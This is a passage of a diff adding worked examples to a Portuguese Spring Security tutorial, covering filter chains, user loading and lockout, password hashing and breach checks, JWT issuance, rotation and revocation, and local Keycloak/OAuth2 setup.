@@ -210,6 +210,215 @@ String perfil(@AuthenticationPrincipal UserDetails usuario) {
 
 Fora de controllers, use `SecurityContextHolder.getContext().getAuthentication()`. Cuidado: o contexto fica **preso à thread**; em `@Async` ou `CompletableFuture` ele **não é propagado** sozinho (use `DelegatingSecurityContextExecutor` ou equivalente).
 
+### Mais exemplos na prática
+
+#### Uma configuração de API, comentada linha a linha
+
+```java
+@Configuration
+@EnableWebSecurity
+@EnableMethodSecurity                       // habilita @PreAuthorize (tópico 8)
+class SecurityConfig {
+
+    @Bean
+    SecurityFilterChain api(HttpSecurity http, JwtAuthenticationConverter conversor) throws Exception {
+        return http
+            .securityMatcher("/api/**")                       // esta cadeia só vale para /api/**
+            .csrf(AbstractHttpConfigurer::disable)            // API Bearer, sem cookies (tópico 9)
+            .cors(Customizer.withDefaults())                  // usa o bean CorsConfigurationSource
+            .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
+            .authorizeHttpRequests(a -> a
+                .requestMatchers(HttpMethod.POST, "/api/auth/login", "/api/auth/cadastro").permitAll()
+                .requestMatchers(HttpMethod.GET,  "/api/publico/**").permitAll()
+                .requestMatchers("/api/admin/**").hasRole("ADMIN")
+                .anyRequest().authenticated())                // nada escapa
+            .oauth2ResourceServer(o -> o.jwt(j -> j.jwtAuthenticationConverter(conversor)))
+            .exceptionHandling(e -> e
+                .authenticationEntryPoint(this::naoAutenticado)
+                .accessDeniedHandler(this::acessoNegado))
+            .headers(h -> h.frameOptions(FrameOptionsConfig::deny))
+            .build();
+    }
+
+    private void naoAutenticado(HttpServletRequest req, HttpServletResponse res, AuthenticationException ex)
+            throws IOException { escrever(res, 401, "Não autenticado", req.getRequestURI()); }
+
+    private void acessoNegado(HttpServletRequest req, HttpServletResponse res, AccessDeniedException ex)
+            throws IOException { escrever(res, 403, "Acesso negado", req.getRequestURI()); }
+
+    private void escrever(HttpServletResponse res, int status, String titulo, String caminho)
+            throws IOException {
+        res.setStatus(status);
+        res.setContentType(MediaType.APPLICATION_PROBLEM_JSON_VALUE);
+        res.setCharacterEncoding(StandardCharsets.UTF_8.name());
+        res.getWriter().write("""
+            {"type":"about:blank","title":"%s","status":%d,"instance":"%s"}"""
+            .formatted(titulo, status, caminho));
+    }
+}
+```
+
+#### Vendo a cadeia de filtros de verdade
+
+```yaml
+logging:
+  level:
+    org.springframework.security: DEBUG
+    org.springframework.security.web.FilterChainProxy: TRACE
+```
+
+```text
+Securing GET /api/pedidos/1
+Invoking DisableEncodeUrlFilter (1/12)
+Invoking WebAsyncManagerIntegrationFilter (2/12)
+Invoking SecurityContextHolderFilter (3/12)
+Invoking HeaderWriterFilter (4/12)
+Invoking CorsFilter (5/12)
+Invoking BearerTokenAuthenticationFilter (6/12)
+Invoking AnonymousAuthenticationFilter (9/12)
+Invoking ExceptionTranslationFilter (11/12)
+Invoking AuthorizationFilter (12/12)
+Secured GET /api/pedidos/1
+```
+
+```java
+@Component
+class ListaFiltros implements ApplicationRunner {
+    private final FilterChainProxy proxy;
+    ListaFiltros(FilterChainProxy proxy) { this.proxy = proxy; }
+    @Override public void run(ApplicationArguments args) {
+        proxy.getFilterChains().forEach(c ->
+            c.getFilters().forEach(f -> System.out.println(f.getClass().getSimpleName())));
+    }
+}
+```
+
+#### Duas cadeias: API sem estado e painel com formulário
+
+```java
+@Bean @Order(1)
+SecurityFilterChain apiChain(HttpSecurity http) throws Exception {
+    http.securityMatcher("/api/**")
+        .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
+        .csrf(AbstractHttpConfigurer::disable)
+        .authorizeHttpRequests(a -> a.anyRequest().authenticated())
+        .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()));
+    return http.build();
+}
+
+@Bean @Order(2)
+SecurityFilterChain painelChain(HttpSecurity http) throws Exception {
+    http.securityMatcher("/painel/**")
+        .authorizeHttpRequests(a -> a
+            .requestMatchers("/painel/login", "/css/**", "/js/**").permitAll()
+            .anyRequest().hasRole("ADMIN"))
+        .formLogin(f -> f.loginPage("/painel/login").defaultSuccessUrl("/painel", true))
+        .logout(l -> l.logoutUrl("/painel/logout").logoutSuccessUrl("/painel/login?saiu"))
+        .rememberMe(r -> r.tokenValiditySeconds(604800).key("${app.remember.key}"));
+    return http.build();
+}
+
+@Bean @Order(3)
+SecurityFilterChain restoChain(HttpSecurity http) throws Exception {
+    http.authorizeHttpRequests(a -> a.anyRequest().denyAll());   // tudo que sobrou é negado
+    return http.build();
+}
+```
+
+#### Liberando recursos estáticos sem passar pela cadeia
+
+```java
+@Bean
+WebSecurityCustomizer ignorarEstaticos() {
+    return web -> web.ignoring().requestMatchers("/favicon.ico", "/img/**", "/css/**");
+}
+```
+
+Cuidado: o que é ignorado **não recebe nenhum filtro de segurança**, nem cabeçalhos de proteção. Para conteúdo que não é estático, use `permitAll()` em vez de `ignoring()`.
+
+#### Usuários em memória, só para começar
+
+```java
+@Bean
+UserDetailsService usuariosDeTeste(PasswordEncoder encoder) {
+    UserDetails user = User.withUsername("ana")
+        .password(encoder.encode("senha-de-teste-1"))
+        .roles("USER").build();
+    UserDetails admin = User.withUsername("root")
+        .password(encoder.encode("senha-de-teste-2"))
+        .roles("ADMIN", "USER").build();
+    return new InMemoryUserDetailsManager(user, admin);
+}
+```
+
+Isso é para **estudo e teste**. Em qualquer ambiente real, carregue do banco (tópico 2) e nunca deixe senhas no código.
+
+#### Lendo o usuário autenticado em qualquer lugar
+
+```java
+@GetMapping("/api/eu")
+Map<String, Object> eu(Authentication auth,
+                       @AuthenticationPrincipal Jwt jwt,
+                       @CurrentSecurityContext(expression = "authentication.name") String nome) {
+    return Map.of("nome", nome, "sub", jwt.getSubject(),
+                  "authorities", auth.getAuthorities().toString());
+}
+```
+
+```java
+@Service
+class ContextoUsuario {
+    String loginAtual() {
+        Authentication a = SecurityContextHolder.getContext().getAuthentication();
+        if (a == null || !a.isAuthenticated() || a instanceof AnonymousAuthenticationToken) {
+            throw new IllegalStateException("sem usuário autenticado");
+        }
+        return a.getName();
+    }
+}
+```
+
+```java
+// propagando o contexto para outra thread (@Async não leva o SecurityContext sozinho)
+@Bean
+Executor executorComSeguranca() {
+    var ex = new ThreadPoolTaskExecutor();
+    ex.initialize();
+    return new DelegatingSecurityContextExecutor(ex);
+}
+```
+
+#### Testando a cadeia
+
+```java
+@WebMvcTest(PedidoController.class)
+class SecurityIT {
+
+    @Autowired MockMvc mvc;
+
+    @Test void semCredencialDa401() throws Exception {
+        mvc.perform(get("/api/pedidos")).andExpect(status().isUnauthorized());
+    }
+
+    @Test @WithMockUser(username = "ana", roles = "USER")
+    void usuarioComumNaoEntraNoAdmin() throws Exception {
+        mvc.perform(get("/api/admin/usuarios")).andExpect(status().isForbidden());
+    }
+
+    @Test void comJwtDeAdminEntra() throws Exception {
+        mvc.perform(get("/api/admin/usuarios")
+                .with(jwt().authorities(new SimpleGrantedAuthority("ROLE_ADMIN"))))
+           .andExpect(status().isOk());
+    }
+
+    @Test void publicoAbreSemToken() throws Exception {
+        mvc.perform(get("/api/publico/catalogo")).andExpect(status().isOk());
+    }
+}
+```
+
+---
+
 ### Erros comuns
 
 - **Desabilitar o CSRF "porque deu erro 403"** sem entender o motivo (tópico 9).
@@ -401,6 +610,208 @@ private void escreverErro(HttpServletResponse res, int status, String msg) throw
 
 Use as três em camadas: a rota barra o óbvio, o método protege a operação e o domínio garante a regra de negócio.
 
+### Mais exemplos na prática
+
+#### Cadastro completo, com os cuidados certos
+
+```java
+public record CadastroRequest(
+    @NotBlank @Email @Size(max = 180) String email,
+    @NotBlank @Size(min = 10, max = 64) String senha,        // máximo por causa do BCrypt (tópico 3)
+    @NotBlank @Size(max = 120) String nome) {
+
+    @Override public String toString() { return "CadastroRequest[email=%s, senha=***]".formatted(email); }
+}
+```
+
+```java
+@Service
+class CadastroService {
+
+    private final UsuarioRepository repo;
+    private final PapelRepository papeis;
+    private final PasswordEncoder encoder;
+
+    CadastroService(UsuarioRepository repo, PapelRepository papeis, PasswordEncoder encoder) {
+        this.repo = repo; this.papeis = papeis; this.encoder = encoder;
+    }
+
+    @Transactional
+    public void cadastrar(CadastroRequest req) {
+        Papel user = papeis.findByNome("USER").orElseThrow();
+        try {
+            Usuario u = new Usuario(req.email().toLowerCase().trim(),
+                                    encoder.encode(req.senha()),
+                                    req.nome(),
+                                    Set.of(user));                    // o PAPEL vem do servidor
+            repo.saveAndFlush(u);
+        } catch (DataIntegrityViolationException e) {
+            // e-mail já existe: NÃO conte isso ao cliente (enumeração de usuários)
+            log.info("tentativa de cadastro com e-mail existente");
+        }
+        // resposta idêntica nos dois casos; a confirmação vai por e-mail
+    }
+}
+```
+
+```java
+@PostMapping("/api/auth/cadastro")
+@ResponseStatus(HttpStatus.ACCEPTED)
+void cadastrar(@Valid @RequestBody CadastroRequest req) { service.cadastrar(req); }
+```
+
+#### `UserDetailsService` com conta bloqueada e expirada
+
+```java
+@Service
+class UsuarioDetailsService implements UserDetailsService {
+
+    private final UsuarioRepository repo;
+    UsuarioDetailsService(UsuarioRepository repo) { this.repo = repo; }
+
+    @Override
+    @Transactional(readOnly = true)
+    public UserDetails loadUserByUsername(String email) {
+        Usuario u = repo.findByEmailIgnoreCaseWithPapeis(email)
+            .orElseThrow(() -> new UsernameNotFoundException("Credenciais inválidas"));
+
+        return User.builder()
+            .username(u.getEmail())
+            .password(u.getSenhaHash())
+            .disabled(!u.isAtivo())
+            .accountLocked(u.getBloqueadoAte() != null && u.getBloqueadoAte().isAfter(Instant.now()))
+            .credentialsExpired(u.getSenhaExpiraEm() != null && u.getSenhaExpiraEm().isBefore(Instant.now()))
+            .authorities(authorities(u))
+            .build();
+    }
+
+    private List<GrantedAuthority> authorities(Usuario u) {
+        return u.getPapeis().stream()
+            .flatMap(p -> Stream.concat(
+                Stream.of(new SimpleGrantedAuthority("ROLE_" + p.getNome())),
+                p.getPermissoes().stream().map(x -> new SimpleGrantedAuthority(x.getNome()))))
+            .map(GrantedAuthority.class::cast)
+            .toList();
+    }
+}
+```
+
+```java
+@Query("select distinct u from Usuario u left join fetch u.papeis p left join fetch p.permissoes where lower(u.email) = lower(:email)")
+Optional<Usuario> findByEmailIgnoreCaseWithPapeis(@Param("email") String email);
+```
+
+> `join fetch` aqui evita `LazyInitializationException` e N+1 em **toda** requisição autenticada (Fase 5, tópico 10).
+
+#### `UserDetails` próprio, carregando o id
+
+```java
+public class UsuarioAutenticado implements UserDetails {
+
+    private final Long id;
+    private final String email;
+    private final String senhaHash;
+    private final boolean ativo;
+    private final List<GrantedAuthority> authorities;
+
+    public UsuarioAutenticado(Usuario u, List<GrantedAuthority> authorities) {
+        this.id = u.getId(); this.email = u.getEmail(); this.senhaHash = u.getSenhaHash();
+        this.ativo = u.isAtivo(); this.authorities = authorities;
+    }
+
+    public Long getId() { return id; }                       // o que faltava: o id, sem nova consulta
+    @Override public String getUsername() { return email; }
+    @Override public String getPassword() { return senhaHash; }
+    @Override public Collection<? extends GrantedAuthority> getAuthorities() { return authorities; }
+    @Override public boolean isEnabled() { return ativo; }
+}
+```
+
+```java
+@GetMapping("/api/eu/pedidos")
+List<PedidoDto> meusPedidos(@AuthenticationPrincipal UsuarioAutenticado usuario) {
+    return service.doUsuario(usuario.getId());
+}
+```
+
+#### Contando falhas de login com eventos
+
+```java
+@Component
+class TentativasDeLogin {
+
+    private final UsuarioRepository repo;
+    TentativasDeLogin(UsuarioRepository repo) { this.repo = repo; }
+
+    @EventListener
+    @Transactional
+    public void falhou(AuthenticationFailureBadCredentialsException e) {
+        String email = String.valueOf(e.getAuthentication().getName());
+        repo.findByEmailIgnoreCase(email).ifPresent(u -> {
+            u.registrarFalha();                                    // incrementa contador
+            if (u.getFalhasLogin() >= 5) u.bloquearPor(Duration.ofMinutes(15));
+            log.warn("falha de login email={} total={}", mascarar(email), u.getFalhasLogin());
+        });
+    }
+
+    @EventListener
+    @Transactional
+    public void sucesso(AuthenticationSuccessEvent e) {
+        repo.findByEmailIgnoreCase(e.getAuthentication().getName())
+            .ifPresent(Usuario::zerarFalhas);
+    }
+
+    private String mascarar(String email) {
+        int at = email.indexOf('@');
+        return at <= 1 ? "***" : email.charAt(0) + "***" + email.substring(at);
+    }
+}
+```
+
+#### Troca de senha (exige a senha atual)
+
+```java
+public record TrocaSenhaRequest(@NotBlank String senhaAtual,
+                                @NotBlank @Size(min = 10, max = 64) String novaSenha) {}
+```
+
+```java
+@Transactional
+public void trocarSenha(Long usuarioId, TrocaSenhaRequest req) {
+    Usuario u = repo.findById(usuarioId).orElseThrow();
+
+    if (!encoder.matches(req.senhaAtual(), u.getSenhaHash())) {
+        throw new BadCredentialsException("Senha atual inválida");
+    }
+    if (encoder.matches(req.novaSenha(), u.getSenhaHash())) {
+        throw new RegraDeNegocio("A nova senha deve ser diferente da atual");
+    }
+
+    u.definirSenha(encoder.encode(req.novaSenha()));
+    u.incrementarTokenVersion();                 // invalida JWTs antigos (tópico 4)
+    refreshTokens.revogarTodosDoUsuario(u.getId());
+    eventos.publishEvent(new SenhaAlterada(u.getId(), u.getEmail()));   // e-mail de aviso
+}
+```
+
+#### 401 e 403, lado a lado
+
+```bash
+# sem token
+curl -i http://localhost:8080/api/pedidos
+# HTTP/1.1 401  {"title":"Não autenticado","status":401}
+
+# com token de USER tentando rota de ADMIN
+curl -i -H "Authorization: Bearer $TOKEN_USER" http://localhost:8080/api/admin/usuarios
+# HTTP/1.1 403  {"title":"Acesso negado","status":403}
+
+# token expirado
+curl -i -H "Authorization: Bearer $TOKEN_VELHO" http://localhost:8080/api/pedidos
+# HTTP/1.1 401  WWW-Authenticate: Bearer error="invalid_token", error_description="Jwt expired at …"
+```
+
+---
+
 ### Erros comuns
 
 - Mensagens diferentes para "e-mail não existe" e "senha errada" (permite **enumerar usuários**).
@@ -547,6 +958,199 @@ record CadastroRequest(
 ### Nunca registre senhas
 
 Cuidado com `log.info("login: {}", request)`: se o `record` tiver a senha, ela vai para o log. Sobrescreva `toString()` ou **não** logue o objeto inteiro.
+
+### Mais exemplos na prática
+
+#### Comparando algoritmos na prática
+
+```java
+class ComparacaoDeHashes {
+
+    public static void main(String[] args) throws Exception {
+        String senha = "MinhaSenhaForte#2026";
+
+        // ERRADO: rápido demais para senha
+        var sha = MessageDigest.getInstance("SHA-256");
+        System.out.println("sha256   : " + HexFormat.of().formatHex(sha.digest(senha.getBytes())));
+        // sempre o MESMO resultado → rainbow table resolve
+
+        // CERTO: lento e com salt embutido
+        var bcrypt = new BCryptPasswordEncoder(12);
+        System.out.println("bcrypt #1: " + bcrypt.encode(senha));
+        System.out.println("bcrypt #2: " + bcrypt.encode(senha));   // DIFERENTE do #1
+    }
+}
+```
+
+```text
+sha256   : 1f8ac10f23c5b5bc1167bda84b833e5c057a77d2… (idêntico sempre)
+bcrypt #1: $2a$12$Qa0Z1oS2eF7…
+bcrypt #2: $2a$12$7xLm9kR4tY2…        ← salt diferente, e ambos passam em matches()
+```
+
+#### Medindo o custo para escolher o seu
+
+```java
+@Component
+class CalibragemBCrypt implements ApplicationRunner {
+
+    @Override public void run(ApplicationArguments args) {
+        for (int custo = 8; custo <= 15; custo++) {
+            var enc = new BCryptPasswordEncoder(custo);
+            long t0 = System.nanoTime();
+            enc.encode("senha-de-calibragem");
+            long ms = (System.nanoTime() - t0) / 1_000_000;
+            System.out.printf("custo %2d → %4d ms%n", custo, ms);
+        }
+    }
+}
+```
+
+```text
+custo  8 →   15 ms
+custo 10 →   60 ms
+custo 12 →  240 ms     ← alvo típico: 100 a 500 ms
+custo 14 →  980 ms
+```
+
+Escolha o maior custo cujo tempo ainda seja aceitável no seu endpoint de login, lembrando que ele será pago em **toda** autenticação.
+
+#### `DelegatingPasswordEncoder` e migração transparente
+
+```java
+@Bean
+PasswordEncoder passwordEncoder() {
+    String padrao = "bcrypt";
+    Map<String, PasswordEncoder> encoders = new HashMap<>();
+    encoders.put("bcrypt", new BCryptPasswordEncoder(12));
+    encoders.put("argon2", Argon2PasswordEncoder.defaultsForSpringSecurity_v5_8());
+    encoders.put("pbkdf2", Pbkdf2PasswordEncoder.defaultsForSpringSecurity_v5_8());
+    encoders.put("noop",   NoOpPasswordEncoder.getInstance());     // só para ler hashes legados!
+
+    var delegating = new DelegatingPasswordEncoder(padrao, encoders);
+    delegating.setDefaultPasswordEncoderForMatches(encoders.get("noop"));  // hashes antigos sem prefixo
+    return delegating;
+}
+```
+
+```text
+{bcrypt}$2a$12$…
+{argon2@SpringSecurity_v5_8}$argon2id$v=19$m=16384,t=2,p=1$…
+```
+
+```java
+// re-hash automático no login
+@Service
+class ReHashService implements UserDetailsPasswordService {
+
+    private final UsuarioRepository repo;
+    private final PasswordEncoder encoder;
+
+    @Override
+    @Transactional
+    public UserDetails updatePassword(UserDetails user, String novoHash) {
+        repo.findByEmailIgnoreCase(user.getUsername())
+            .ifPresent(u -> u.definirSenha(novoHash));     // o Spring chama isso quando detecta hash antigo
+        return user;
+    }
+}
+```
+
+#### Argon2id (recomendação atual da OWASP)
+
+```xml
+<dependency>
+    <groupId>org.bouncycastle</groupId>
+    <artifactId>bcprov-jdk18on</artifactId>
+</dependency>
+```
+
+```java
+@Bean
+PasswordEncoder argon2() {
+    // (saltLength, hashLength, paralelismo, memóriaEmKB, iterações) — confira os parâmetros recomendados
+    return new Argon2PasswordEncoder(16, 32, 1, 1 << 14, 2);
+}
+```
+
+#### Bloqueando senhas comuns e vazadas
+
+```java
+@Component
+class VerificadorDeSenhaFraca {
+
+    private static final Set<String> PIORES = Set.of(
+        "123456789", "senha123456", "password123", "qwertyuiop", "11111111");
+
+    void validar(String senha, String email) {
+        String s = senha.toLowerCase();
+        if (PIORES.contains(s)) throw new SenhaFraca("Esta senha é muito comum");
+        if (s.contains(email.split("@")[0].toLowerCase())) throw new SenhaFraca("A senha não pode conter seu e-mail");
+        if (s.chars().distinct().count() < 5) throw new SenhaFraca("A senha é muito repetitiva");
+    }
+}
+```
+
+Consulta a vazamentos com **k-anonymity** (só os 5 primeiros caracteres do hash saem da sua máquina):
+
+```java
+@Service
+class VazamentoService {
+
+    private final RestClient client;   // https://api.pwnedpasswords.com
+
+    boolean jaVazou(String senha) {
+        String sha1 = HexFormat.of().formatHex(
+            MessageDigest.getInstance("SHA-1").digest(senha.getBytes(StandardCharsets.UTF_8))).toUpperCase();
+        String prefixo = sha1.substring(0, 5), sufixo = sha1.substring(5);
+
+        String corpo = client.get().uri("/range/{p}", prefixo).retrieve().body(String.class);
+        return corpo.lines().anyMatch(l -> l.startsWith(sufixo));     // a senha NUNCA é enviada
+    }
+}
+```
+
+#### Validação de política no cadastro
+
+```java
+public record CadastroRequest(
+    @NotBlank @Email String email,
+    @NotBlank
+    @Size(min = 12, max = 64, message = "use de 12 a 64 caracteres (frases longas são ótimas)")
+    String senha) {}
+```
+
+```text
+Diretrizes modernas (NIST):
+✓ tamanho mínimo generoso (12+) e máximo alto (64+)
+✓ permitir espaços, símbolos e colar do gerenciador de senhas
+✓ bloquear senhas comuns e vazadas
+✗ NÃO exigir troca periódica sem motivo
+✗ NÃO exigir composição artificial ("1 maiúscula, 1 símbolo…")
+✗ NÃO usar perguntas secretas ("nome do seu cachorro")
+```
+
+#### Nunca registre a senha
+
+```java
+// RUIM
+log.info("login recebido: {}", request);               // o toString do record imprime a senha
+
+// BOM: record com toString próprio (como no tópico 2) e log do que importa
+log.info("login recebido email={}", mascarar(request.email()));
+```
+
+```xml
+<!-- logback: rede de segurança que apaga padrões sensíveis -->
+<configuration>
+  <conversionRule conversionWord="mask" class="br.com.loja.log.MascaraConverter"/>
+  <appender name="CONSOLE" class="ch.qos.logback.core.ConsoleAppender">
+    <encoder><pattern>%d %-5level %mask%n</pattern></encoder>
+  </appender>
+</configuration>
+```
+
+---
 
 ### Erros comuns
 
@@ -791,6 +1395,226 @@ Como o servidor não guarda sessão, "logout" de um JWT não o invalida. Estrat�
 | Dados sensíveis no payload | Qualquer um lê | Payload só com o mínimo |
 | Roubo via XSS | Token em `localStorage` | `HttpOnly`, CSP, sanitização |
 
+### Mais exemplos na prática
+
+#### Decodificando um JWT na mão (prova de que não é segredo)
+
+```bash
+TOKEN="eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMiIsInJvbGVzIjpbIkFETUlOIl19.abc"
+
+echo $TOKEN | cut -d. -f1 | base64 -d 2>/dev/null; echo    # {"alg":"HS256"}
+echo $TOKEN | cut -d. -f2 | base64 -d 2>/dev/null; echo    # {"sub":"12","roles":["ADMIN"]}
+```
+
+Qualquer pessoa com o token lê o payload. A assinatura impede **alterar**, não **ler**.
+
+#### Serviço de tokens completo (access + refresh com rotação)
+
+```java
+@Service
+class TokenService {
+
+    private final JwtEncoder encoder;
+    private final RefreshTokenRepository refreshRepo;
+    private final JwtProperties props;
+
+    TokenRespostaDto emitirPar(UsuarioAutenticado usuario, UUID familia) {
+        Instant agora = Instant.now();
+
+        JwtClaimsSet claims = JwtClaimsSet.builder()
+            .issuer(props.issuer())
+            .audience(List.of(props.audience()))
+            .subject(usuario.getId().toString())
+            .issuedAt(agora)
+            .expiresAt(agora.plus(props.accessTtl()))
+            .id(UUID.randomUUID().toString())
+            .claim("email", usuario.getUsername())
+            .claim("roles", usuario.getAuthorities().stream()
+                .map(GrantedAuthority::getAuthority)
+                .filter(a -> a.startsWith("ROLE_")).map(a -> a.substring(5)).toList())
+            .claim("tv", usuario.getTokenVersion())            // versão: invalida tudo ao trocar a senha
+            .build();
+
+        String access = encoder.encode(JwtEncoderParameters.from(
+            JwsHeader.with(MacAlgorithm.HS256).build(), claims)).getTokenValue();
+
+        String refresh = gerarOpaco();
+        refreshRepo.save(new RefreshToken(
+            usuario.getId(), sha256(refresh),                  // guarda só o HASH
+            familia != null ? familia : UUID.randomUUID(),
+            agora.plus(props.refreshTtl())));
+
+        return new TokenRespostaDto(access, refresh, "Bearer", props.accessTtl().toSeconds());
+    }
+
+    private String gerarOpaco() {
+        byte[] b = new byte[32];
+        new SecureRandom().nextBytes(b);
+        return Base64.getUrlEncoder().withoutPadding().encodeToString(b);
+    }
+
+    private String sha256(String valor) {
+        try {
+            return HexFormat.of().formatHex(MessageDigest.getInstance("SHA-256")
+                .digest(valor.getBytes(StandardCharsets.UTF_8)));
+        } catch (NoSuchAlgorithmException e) { throw new IllegalStateException(e); }
+    }
+}
+```
+
+#### Renovação com detecção de reuso
+
+```java
+@Service
+class RefreshService {
+
+    @Transactional
+    public TokenRespostaDto renovar(String refreshBruto) {
+        String hash = sha256(refreshBruto);
+        RefreshToken token = repo.findByTokenHash(hash)
+            .orElseThrow(() -> new BadCredentialsException("Refresh token inválido"));
+
+        if (token.isUsado()) {
+            // alguém está reusando um token já rotacionado: provável roubo
+            repo.revogarFamilia(token.getFamilia());
+            log.warn("reuso de refresh token detectado usuario={} familia={}",
+                     token.getUsuarioId(), token.getFamilia());
+            throw new BadCredentialsException("Sessão encerrada por segurança");
+        }
+        if (token.getExpiraEm().isBefore(Instant.now())) {
+            throw new BadCredentialsException("Refresh token expirado");
+        }
+
+        token.marcarUsado();                                  // rotação
+        UsuarioAutenticado u = carregar(token.getUsuarioId());
+        return tokenService.emitirPar(u, token.getFamilia()); // mesma família
+    }
+}
+```
+
+```java
+@PostMapping("/api/auth/logout")
+@ResponseStatus(HttpStatus.NO_CONTENT)
+void logout(@RequestBody RefreshRequest req) { refreshService.revogar(req.refreshToken()); }
+```
+
+#### Chaves assimétricas (RS256) e JWKS
+
+```bash
+openssl genpkey -algorithm RSA -out private.pem -pkeyopt rsa_keygen_bits:2048
+openssl rsa -pubout -in private.pem -out public.pem
+```
+
+```java
+@Configuration
+class JwtRsaConfig {
+
+    @Bean
+    JWKSource<SecurityContext> jwkSource(RSAPublicKey pub, RSAPrivateKey priv) {
+        RSAKey chave = new RSAKey.Builder(pub).privateKey(priv).keyID("principal-2026").build();
+        return new ImmutableJWKSet<>(new JWKSet(chave));
+    }
+
+    @Bean JwtEncoder jwtEncoder(JWKSource<SecurityContext> jwks) { return new NimbusJwtEncoder(jwks); }
+
+    @Bean JwtDecoder jwtDecoder(RSAPublicKey pub) {
+        return NimbusJwtDecoder.withPublicKey(pub).signatureAlgorithm(SignatureAlgorithm.RS256).build();
+    }
+}
+```
+
+```yaml
+# os outros serviços só precisam disso: nenhuma chave privada sai do emissor
+spring.security.oauth2.resourceserver.jwt.jwk-set-uri: https://auth.loja.com/.well-known/jwks.json
+```
+
+#### Validadores extras: emissor, audiência e versão do token
+
+```java
+@Bean
+JwtDecoder jwtDecoder(JwtProperties props, UsuarioRepository repo) {
+    NimbusJwtDecoder decoder = NimbusJwtDecoder.withSecretKey(chave(props)).build();
+
+    OAuth2TokenValidator<Jwt> padrao = JwtValidators.createDefaultWithIssuer(props.issuer());
+
+    OAuth2TokenValidator<Jwt> audiencia = jwt -> jwt.getAudience().contains(props.audience())
+        ? OAuth2TokenValidatorResult.success()
+        : OAuth2TokenValidatorResult.failure(new OAuth2Error("invalid_token", "audiência inválida", null));
+
+    OAuth2TokenValidator<Jwt> versao = jwt -> {
+        Integer tv = jwt.getClaim("tv");
+        Integer atual = repo.tokenVersionDe(Long.valueOf(jwt.getSubject()));
+        return Objects.equals(tv, atual)
+            ? OAuth2TokenValidatorResult.success()
+            : OAuth2TokenValidatorResult.failure(new OAuth2Error("invalid_token", "token revogado", null));
+    };
+
+    decoder.setJwtValidator(new DelegatingOAuth2TokenValidator<>(padrao, audiencia, versao));
+    return decoder;
+}
+```
+
+> O validador de versão consulta o banco a cada requisição. Em volume alto, guarde o `tokenVersion` em cache (Fase 5, tópico 14) com TTL curto.
+
+#### Lista de bloqueio por `jti` no Redis
+
+```java
+@Service
+class RevogacaoService {
+
+    private final StringRedisTemplate redis;
+
+    void revogar(Jwt jwt) {
+        Duration restante = Duration.between(Instant.now(), jwt.getExpiresAt());
+        if (!restante.isNegative()) {
+            redis.opsForValue().set("jwt:bloqueado:" + jwt.getId(), "1", restante);   // TTL = vida restante
+        }
+    }
+
+    boolean estaRevogado(String jti) {
+        return Boolean.TRUE.equals(redis.hasKey("jwt:bloqueado:" + jti));
+    }
+}
+```
+
+#### Testando o fluxo completo com `curl`
+
+```bash
+# 1) login
+curl -s -X POST localhost:8080/api/auth/login \
+  -H 'Content-Type: application/json' \
+  -d '{"email":"ana@x.com","senha":"senha-de-teste-123"}' | tee /tmp/t.json
+
+ACCESS=$(jq -r .accessToken /tmp/t.json)
+REFRESH=$(jq -r .refreshToken /tmp/t.json)
+
+# 2) usando o access token
+curl -s -H "Authorization: Bearer $ACCESS" localhost:8080/api/eu
+
+# 3) renovando
+curl -s -X POST localhost:8080/api/auth/refresh \
+  -H 'Content-Type: application/json' -d "{\"refreshToken\":\"$REFRESH\"}"
+
+# 4) reusando o refresh antigo → deve falhar e derrubar a família inteira
+curl -i -X POST localhost:8080/api/auth/refresh \
+  -H 'Content-Type: application/json' -d "{\"refreshToken\":\"$REFRESH\"}"
+```
+
+#### Armazenamento no cliente: cookie `HttpOnly` para o refresh
+
+```java
+ResponseCookie cookie = ResponseCookie.from("refresh", refreshToken)
+    .httpOnly(true).secure(true).sameSite("Strict")
+    .path("/api/auth/refresh")                 // só vai nessa rota
+    .maxAge(Duration.ofDays(7)).build();
+
+return ResponseEntity.ok()
+    .header(HttpHeaders.SET_COOKIE, cookie.toString())
+    .body(new TokenResposta(accessToken, "Bearer", 900));   // access fica só em memória no front
+```
+
+---
+
 ### Erros comuns
 
 - Achar que JWT "criptografa" os dados.
@@ -941,6 +1765,208 @@ Você pode **ser** o servidor de autorização. O **Spring Authorization Server*
 - Valide **`iss`**, **`aud`**, `exp` e o **scope** na API.
 - Guarde **client secrets** em cofre, nunca no front-end.
 - Tokens de acesso curtos; refresh com rotação.
+
+### Mais exemplos na prática
+
+#### Keycloak local para estudar
+
+```yaml
+services:
+  keycloak:
+    image: quay.io/keycloak/keycloak:latest
+    command: ["start-dev", "--http-port=8081"]
+    environment:
+      KC_BOOTSTRAP_ADMIN_USERNAME: admin
+      KC_BOOTSTRAP_ADMIN_PASSWORD: admin
+    ports: ["8081:8081"]
+```
+
+```bash
+# 1) criar realm "loja", 2) criar client "loja-api" (bearer-only) e "loja-web" (public, PKCE)
+# 3) criar usuário e senha, 4) conferir os endpoints:
+curl -s http://localhost:8081/realms/loja/.well-known/openid-configuration | jq '.authorization_endpoint, .token_endpoint, .jwks_uri'
+```
+
+#### Client credentials, ponta a ponta
+
+```bash
+curl -s -X POST http://localhost:8081/realms/loja/protocol/openid-connect/token \
+  -d grant_type=client_credentials \
+  -d client_id=servico-relatorios \
+  -d client_secret=$SEGREDO | jq -r .access_token
+```
+
+```java
+// no Spring, o lado cliente faz isso sozinho
+@Bean
+OAuth2AuthorizedClientManager clientManager(ClientRegistrationRepository registros,
+                                            OAuth2AuthorizedClientService servico) {
+    var provider = OAuth2AuthorizedClientProviderBuilder.builder()
+        .clientCredentials()
+        .refreshToken()
+        .build();
+    var manager = new AuthorizedClientServiceOAuth2AuthorizedClientManager(registros, servico);
+    manager.setAuthorizedClientProvider(provider);
+    return manager;
+}
+```
+
+```yaml
+spring:
+  security:
+    oauth2:
+      client:
+        registration:
+          relatorios:
+            client-id: servico-relatorios
+            client-secret: ${RELATORIOS_SECRET}
+            authorization-grant-type: client_credentials
+            scope: relatorios:ler
+        provider:
+          relatorios:
+            token-uri: http://localhost:8081/realms/loja/protocol/openid-connect/token
+```
+
+```java
+@Bean
+RestClient relatoriosClient(RestClient.Builder builder, OAuth2AuthorizedClientManager manager) {
+    var interceptor = new OAuth2ClientHttpRequestInterceptor(manager);   // nome varia por versão
